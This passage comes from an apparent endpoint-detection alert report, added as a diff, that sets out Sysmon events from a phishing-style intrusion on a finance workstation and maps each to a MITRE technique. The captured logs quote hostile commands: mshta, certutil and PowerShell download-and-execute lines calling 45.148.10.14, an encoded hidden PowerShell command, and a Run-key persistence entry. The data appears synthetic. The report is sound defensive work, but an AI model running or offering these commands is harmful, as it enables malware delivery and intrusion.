+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1218/">https://attack.mitre.org/techniques/T1218/</a></li><li><a href="https://lolbas-project.github.io/">https://lolbas-project.github.io/</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:16:02 UTC</td><td>1</td><td>mshta.exe http://45.148.10.14/payroll.hta</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:16:02.845Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4104,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:16:02.845&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6108-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6108&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\mshta.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\mshta.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\mshta.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;mshta.exe http://45.148.10.14/payroll.hta&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6109-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6109&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;EXCEL.EXE\&quot; /n \&quot;C:\\Users\\a.hassan\\Downloads\\Payroll_Q4.xlsm\&quot;&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0018 · WH-003</span>
+    <h3>Signed binary proxy execution (mshta, regsvr32, rundll32, certutil)</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:15:41 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1218/">T1218 System Binary Proxy Execution</a></div></div>
+  </div>
+  <p class="desc">A Microsoft-signed binary was used to launch content from a URL or an inline script. These &quot;living off the land&quot; binaries run code that the application allow-list already trusts.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1218/">https://attack.mitre.org/techniques/T1218/</a></li><li><a href="https://lolbas-project.github.io/">https://lolbas-project.github.io/</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:15:41 UTC</td><td>1</td><td>certutil.exe -urlcache -split -f http://45.148.10.14/a.bin C:\Users\a.hassan\AppData\Local\Temp\a.bin</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:15:41.276Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4103,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:15:41.276&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6106-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6106&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\certutil.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\certutil.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\certutil.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;certutil.exe -urlcache -split -f http://45.148.10.14/a.bin C:\\Users\\a.hassan\\AppData\\Local\\Temp\\a.bin&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6107-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6107&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;cmd.exe\&quot; /c certutil -urlcache -split -f http://45.148.10.14/a.bin %TEMP%\\a.bin&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0019 · WH-002</span>
+    <h3>PowerShell download cradle</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:14:25 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1105/">T1105 Ingress Tool Transfer</a></div></div>
+  </div>
+  <p class="desc">PowerShell fetched and ran code from the network in one line. This is the usual second stage of a phishing document or a macro: pull a script down and pipe it straight into Invoke-Expression.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1105/">https://attack.mitre.org/techniques/T1105/</a></li><li><a href="https://learn.microsoft.com/en-us/defender-endpoint/attack-surface-reduction-rules-reference">https://learn.microsoft.com/en-us/defender-endpoint/attack-surface-reduction-rules-reference</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>Image</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:14:25 UTC</td><td>1</td><td>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</td><td>powershell -nop -c \&quot;IEX (New-Object Net.WebClient).DownloadString(&#x27;http://45.148.10.14/stage2.ps1&#x27;)\&quot;</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:14:25.991Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4102,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:14:25.991&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6104-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6104&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;powershell -nop -c \\\&quot;IEX (New-Object Net.WebClient).DownloadString(&#x27;http://45.148.10.14/stage2.ps1&#x27;)\\\&quot;&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6105-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6105&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0020 · WH-001</span>
+    <h3>Encoded PowerShell command line</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:14:22 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1059/001/">T1059.001 Command and Scripting Interpreter: PowerShell</a></div></div>
+  </div>
+  <p class="desc">PowerShell was started with an encoded command block. Attackers encode the script to keep the real payload out of plain-text command line logging; legitimate administrators rarely do this on a workstation.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1059/001/">https://attack.mitre.org/techniques/T1059/001/</a></li><li><a href="https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_powershell_exe">https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_powershell_exe</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>Image</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:14:22 UTC</td><td>1</td><td>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</td><td>powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:14:22.408Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4101,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:14:22.408&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6102-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6102&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6103-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6103&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;WINWORD.EXE\&quot; /n \&quot;C:\\Users\\a.hassan\\Downloads\\Invoice_7741.docm\&quot;&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert medium">
+  <div class="head">
+    <span class="chip medium">Medium</span>
+    <span class="rule-id">ALT-0021 · WH-010</span>
+    <h3>Run key modified</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:54:15 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1547/001/">T1547.001 Boot or Logon Autostart Execution: Registry Run Keys</a></div></div>
+  </div>
+  <p class="desc">A value was written under a Run or RunOnce key, which Windows executes at every logon of the affected user.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1547/001/">https://attack.mitre.org/techniques/T1547/001/</a></li><li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon">https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetObject</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:54:15 UTC</td><td>13</td><td>HKU\S-1-5-21-8842-1104-1104\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\Updater</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 13,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:54:15.883Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4132,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;EventType&quot;,
+            &quot;#text&quot;: &quot;SetValue&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:54:15.883&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6101-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6101&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetObject&quot;,
+            &quot;#text&quot;: &quot;HKU\\S-1-5-21-8842-1104-1104\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Details&quot;,
+            &quot;#text&quot;: &quot;C:\\Users\\a.hassan\\AppData\\Roaming\\Updater\\updater.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert medium">
+  <div class="head">
+    <span class="chip medium">Medium</span>
+    <span class="rule-id">ALT-0022 · WH-015</span>
+    <h3>Repeated failed logons against one account</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:47:04 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">DC-01</div></div>
+    <div><div class="k">User</div><div class="v mono">administrator</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1110/">T1110 Brute Force</a></div></div>
+  </div>
+  <p class="desc">Five or more failed logons for the same account inside ten minutes. A password spray or a brute force looks exactly like this; so does a user with a stale saved password, so check the source address before blocking.</p>
+  <p class="desc muted">Group: <span class="mono">TargetUserName=administrator</span> · 6 events in the window</p>
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1110/">https://attack.mitre.org/techniques/T1110/</a></li><li><a href="https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4625">https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4625</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetUserName</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:47:04 UTC</td><td>4625</td><td>administrator</td></tr><tr><td class="mono">2026-12-19 09:47:13 UTC</td><td>4625</td><td>administrator</td></tr><tr><td class="mono">2026-12-19 09:47:22 UTC</td><td>4625</td><td>administrator</td></tr><tr><td class="mono">2026-12-19 09:47:31 UTC</td><td>4625</td><td>administrator</td></tr><tr><td class="mono">2026-12-19 09:47:40 UTC</td><td>4625</td><td>administrator</td></tr><tr><td class="mono">2026-12-19 09:47:49 UTC</td><td>4625</td><td>administrator</td></tr></tbody></table></div>
+  <details><summary>Raw event data (6 events)</summary><pre>[
+  {
